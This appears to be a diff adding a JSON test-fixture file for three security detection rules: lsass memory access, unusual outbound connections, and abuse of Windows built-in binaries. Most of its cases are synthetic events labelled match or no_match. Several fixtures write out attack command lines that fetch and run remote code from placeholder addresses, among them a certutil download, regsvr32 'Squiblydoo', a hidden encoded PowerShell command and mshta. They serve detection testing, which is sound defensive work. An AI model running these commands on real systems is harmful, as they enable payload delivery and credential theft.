@@ -1,0 +1,306 @@
+[
+  {
+    "id": "lsass_write_mask_renamed",
+    "rule": "8f2c1b64-3a7d-4c1e-9b52-6d0e4f7a1c93",
+    "note": "A dumper copied to an arbitrary name still asks for write access to lsass",
+    "expect": "match",
+    "event": {
+      "Computer": "WS-0142",
+      "TargetImage": "C:\\Windows\\system32\\lsass.exe",
+      "SourceImage": "C:\\Users\\a.elhalawany\\AppData\\Local\\Temp\\svcupdate.exe",
+      "SourceProcessId": 6120,
+      "GrantedAccess": "0x1FFFFF",
+      "CallTrace": "C:\\Windows\\SYSTEM32\\ntdll.dll+9d4c4|C:\\Windows\\System32\\KERNELBASE.dll+2e0be|UNKNOWN"
+    }
+  },
+  {
+    "id": "lsass_dump_module_dbgcore",
+    "rule": "8f2c1b64-3a7d-4c1e-9b52-6d0e4f7a1c93",
+    "note": "Native dump path, read mask only, caller inside dbgcore",
+    "expect": "match",
+    "event": {
+      "Computer": "SRV-APP-02",
+      "TargetImage": "C:\\Windows\\System32\\lsass.exe",
+      "SourceImage": "C:\\Windows\\System32\\rundll32.exe",
+      "SourceProcessId": 4412,
+      "GrantedAccess": "0x1010",
+      "CallTrace": "C:\\Windows\\SYSTEM32\\ntdll.dll+9d4c4|C:\\Windows\\System32\\dbgcore.DLL+1a2b0|UNKNOWN"
+    }
+  },
+  {
+    "id": "lsass_duplicate_handle",
+    "rule": "8f2c1b64-3a7d-4c1e-9b52-6d0e4f7a1c93",
+    "note": "Handle duplication rather than a read open",
+    "expect": "match",
+    "event": {
+      "Computer": "WS-0088",
+      "TargetImage": "C:\\Windows\\System32\\lsass.exe",
+      "SourceImage": "C:\\Users\\public\\update\\rundll32.exe",
+      "SourceProcessId": 7788,
+      "GrantedAccess": "0x40",
+      "CallTrace": "C:\\Windows\\SYSTEM32\\ntdll.dll+9d4c4|UNKNOWN"
+    }
+  },
+  {
+    "id": "lsass_defender_scan",
+    "rule": "8f2c1b64-3a7d-4c1e-9b52-6d0e4f7a1c93",
+    "note": "Read mask from the endpoint product under its own program directory",
+    "expect": "no_match",
+    "event": {
+      "Computer": "WS-0142",
+      "TargetImage": "C:\\Windows\\System32\\lsass.exe",
+      "SourceImage": "C:\\Program Files\\Windows Defender\\MsMpEng.exe",
+      "SourceProcessId": 3020,
+      "GrantedAccess": "0x1010",
+      "CallTrace": "C:\\Windows\\SYSTEM32\\ntdll.dll+9d4c4|UNKNOWN"
+    }
+  },
+  {
+    "id": "lsass_query_limited_only",
+    "rule": "8f2c1b64-3a7d-4c1e-9b52-6d0e4f7a1c93",
+    "note": "Query limited information with no memory read, which is what tasklist does",
+    "expect": "no_match",
+    "event": {
+      "Computer": "WS-0142",
+      "TargetImage": "C:\\Windows\\System32\\lsass.exe",
+      "SourceImage": "C:\\Windows\\System32\\tasklist.exe",
+      "SourceProcessId": 5521,
+      "GrantedAccess": "0x1000",
+      "CallTrace": "C:\\Windows\\SYSTEM32\\ntdll.dll+9d4c4|UNKNOWN"
+    }
+  },
+  {
+    "id": "lsass_wrong_target",
+    "rule": "8f2c1b64-3a7d-4c1e-9b52-6d0e4f7a1c93",
+    "note": "Full access mask but the target is not lsass",
+    "expect": "no_match",
+    "event": {
+      "Computer": "WS-0142",
+      "TargetImage": "C:\\Windows\\System32\\notepad.exe",
+      "SourceImage": "C:\\Users\\a\\AppData\\Local\\Temp\\tool.exe",
+      "SourceProcessId": 6121,
+      "GrantedAccess": "0x1FFFFF",
+      "CallTrace": "C:\\Windows\\SYSTEM32\\ntdll.dll+9d4c4|UNKNOWN"
+    }
+  },
+  {
+    "id": "egress_chrome_high_port",
+    "rule": "c41d7a92-6b0e-4f38-8d15-2a9e5c3b7f60",
+    "note": "Browser beacon to a public address on 4444",
+    "expect": "match",
+    "event": {
+      "Computer": "WS-0310",
+      "Image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+      "User": "CORP\\a.elhalawany",
+      "Initiated": "true",
+      "DestinationIp": "203.0.113.9",
+      "DestinationPort": 4444,
+      "Protocol": "tcp"
+    }
+  },
+  {
+    "id": "egress_word_public_8081",
+    "rule": "c41d7a92-6b0e-4f38-8d15-2a9e5c3b7f60",
+    "note": "Office process reaching a public address on a port it has no reason to use",
+    "expect": "match",
+    "event": {
+      "Computer": "WS-0310",
+      "Image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "User": "CORP\\a.elhalawany",
+      "Initiated": "true",
+      "DestinationIp": "198.51.100.44",
+      "DestinationPort": 8081,
+      "Protocol": "tcp"
+    }
+  },
+  {
+    "id": "egress_browser_https",
+    "rule": "c41d7a92-6b0e-4f38-8d15-2a9e5c3b7f60",
+    "note": "Ordinary browser traffic",
+    "expect": "no_match",
+    "event": {
+      "Computer": "WS-0310",
+      "Image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+      "User": "CORP\\a.elhalawany",
+      "Initiated": "true",
+      "DestinationIp": "142.250.200.14",
+      "DestinationPort": 443,
+      "Protocol": "tcp"
+    }
+  },
+  {
+    "id": "egress_private_destination",
+    "rule": "c41d7a92-6b0e-4f38-8d15-2a9e5c3b7f60",
+    "note": "Internal destination on the same unusual port, excluded by the CIDR filter",
+    "expect": "no_match",
+    "event": {
+      "Computer": "WS-0310",
+      "Image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+      "User": "CORP\\a.elhalawany",
+      "Initiated": "true",
+      "DestinationIp": "10.20.30.40",
+      "DestinationPort": 4444,
+      "Protocol": "tcp"
+    }
+  },
+  {
+    "id": "egress_printer",
+    "rule": "c41d7a92-6b0e-4f38-8d15-2a9e5c3b7f60",
+    "note": "Reader talking to a printer on the print port",
+    "expect": "no_match",
+    "event": {
+      "Computer": "WS-0310",
+      "Image": "C:\\Program Files\\Adobe\\Acrobat DC\\Acrobat\\Acrobat.exe",
+      "User": "CORP\\a.elhalawany",
+      "Initiated": "true",
+      "DestinationIp": "192.168.4.51",
+      "DestinationPort": 9100,
+      "Protocol": "tcp"
+    }
+  },
+  {
+    "id": "egress_inbound_connection",
+    "rule": "c41d7a92-6b0e-4f38-8d15-2a9e5c3b7f60",
+    "note": "Inbound connection to the browser, not an initiated one",
+    "expect": "no_match",
+    "event": {
+      "Computer": "WS-0310",
+      "Image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+      "User": "CORP\\a.elhalawany",
+      "Initiated": "false",
+      "DestinationIp": "203.0.113.9",
+      "DestinationPort": 4444,
+      "Protocol": "tcp"
+    }
+  },
+  {
+    "id": "lolbin_certutil_urlcache",
+    "rule": "2e9b6f13-8c47-4a05-b6d2-71f3c9e0a84d",
+    "note": "Classic certutil download",
+    "expect": "match",
+    "event": {
+      "Computer": "WS-0310",
+      "Image": "C:\\Windows\\System32\\certutil.exe",
+      "CommandLine": "certutil.exe -urlcache -split -f http://203.0.113.9/a.exe C:\\Users\\public\\a.exe",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "User": "CORP\\a.elhalawany"
+    }
+  },
+  {
+    "id": "lolbin_mshta_vbscript",
+    "rule": "2e9b6f13-8c47-4a05-b6d2-71f3c9e0a84d",
+    "note": "Inline scriptlet through mshta",
+    "expect": "match",
+    "event": {
+      "Computer": "WS-0310",
+      "Image": "C:\\Windows\\System32\\mshta.exe",
+      "CommandLine": "mshta.exe vbscript:Close(Execute(\"CreateObject(\"\"WScript.Shell\"\").Run \"\"calc\"\"\"))",
+      "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+      "User": "CORP\\a.elhalawany"
+    }
+  },
+  {
+    "id": "lolbin_regsvr32_scrobj",
+    "rule": "2e9b6f13-8c47-4a05-b6d2-71f3c9e0a84d",
+    "note": "Squiblydoo, remote scriptlet through regsvr32",
+    "expect": "match",
+    "event": {
+      "Computer": "SRV-FILE-01",
+      "Image": "C:\\Windows\\System32\\regsvr32.exe",
+      "CommandLine": "regsvr32.exe /s /u /i:http://198.51.100.44/x.sct scrobj.dll",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "User": "CORP\\svc.deploy"
+    }
+  },
+  {
+    "id": "lolbin_powershell_encoded",
+    "rule": "2e9b6f13-8c47-4a05-b6d2-71f3c9e0a84d",
+    "note": "Encoded command from a shell",
+    "expect": "match",
+    "event": {
+      "Computer": "WS-0310",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQ",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "User": "CORP\\a.elhalawany"
+    }
+  },
+  {
+    "id": "lolbin_certutil_dump",
+    "rule": "2e9b6f13-8c47-4a05-b6d2-71f3c9e0a84d",
+    "note": "Documented certutil use on a local certificate",
+    "expect": "no_match",
+    "event": {
+      "Computer": "SRV-PKI-01",
+      "Image": "C:\\Windows\\System32\\certutil.exe",
+      "CommandLine": "certutil.exe -dump C:\\certs\\root.cer",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "User": "CORP\\pki.admin"
+    }
+  },
+  {
+    "id": "lolbin_regsvr32_local",
+    "rule": "2e9b6f13-8c47-4a05-b6d2-71f3c9e0a84d",
+    "note": "Registering a local component during an install",
+    "expect": "no_match",
+    "event": {
+      "Computer": "WS-0310",
+      "Image": "C:\\Windows\\System32\\regsvr32.exe",
+      "CommandLine": "regsvr32.exe /s \"C:\\Program Files\\Contoso\\Contoso.dll\"",
+      "ParentImage": "C:\\Windows\\System32\\msiexec.exe",
+      "User": "CORP\\a.elhalawany"
+    }
+  },
+  {
+    "id": "lolbin_logon_script",
+    "rule": "2e9b6f13-8c47-4a05-b6d2-71f3c9e0a84d",
+    "note": "Ordinary logon script with no remote content",
+    "expect": "no_match",
+    "event": {
+      "Computer": "WS-0310",
+      "Image": "C:\\Windows\\System32\\wscript.exe",
+      "CommandLine": "wscript.exe //nologo \\\\corp.local\\NETLOGON\\scripts\\map-drives.vbs",
+      "ParentImage": "C:\\Windows\\explorer.exe",
+      "User": "CORP\\a.elhalawany"
+    }
+  },
+  {
+    "id": "lolbin_script_host_remote",
+    "rule": "2e9b6f13-8c47-4a05-b6d2-71f3c9e0a84d",
+    "note": "Script host pulling a remote script from outside the management paths",
+    "expect": "match",
+    "event": {
+      "Computer": "WS-0310",
+      "Image": "C:\\Windows\\System32\\wscript.exe",
+      "CommandLine": "wscript.exe //b https://203.0.113.9/x.vbs",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "User": "CORP\\a.elhalawany"
+    }
+  },
+  {
+    "id": "lolbin_script_host_management",
+    "rule": "2e9b6f13-8c47-4a05-b6d2-71f3c9e0a84d",
+    "note": "Script host with a URL but running from the management share, filtered",
+    "expect": "no_match",
+    "event": {
+      "Computer": "WS-0310",
+      "Image": "C:\\Windows\\System32\\cscript.exe",
+      "CommandLine": "cscript.exe //nologo \\\\corp.local\\NETLOGON\\inventory.vbs http://inventory.corp.local/push",
+      "ParentImage": "C:\\Windows\\System32\\services.exe",
+      "User": "NT AUTHORITY\\SYSTEM"
+    }
+  },
+  {
+    "id": "lolbin_powershell_hidden_local",
+    "rule": "2e9b6f13-8c47-4a05-b6d2-71f3c9e0a84d",
+    "note": "Hidden window but no remote or encoded content, which this rule does not claim to cover",
+    "expect": "no_match",
+    "event": {
+      "Computer": "WS-0310",
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -nop -w hidden -c Get-Process",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "User": "CORP\\a.elhalawany"
+    }
+  }
+]
